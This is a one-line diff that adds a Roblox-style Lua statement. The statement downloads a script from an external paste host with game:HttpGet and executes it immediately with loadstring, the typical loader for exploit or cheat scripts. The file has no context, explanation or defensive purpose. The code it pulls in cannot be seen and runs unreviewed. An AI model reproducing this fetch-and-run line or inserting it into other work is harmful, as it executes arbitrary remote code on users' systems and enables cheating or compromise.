@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/WKJv4P1cxpgfY4Gn/raw"))()
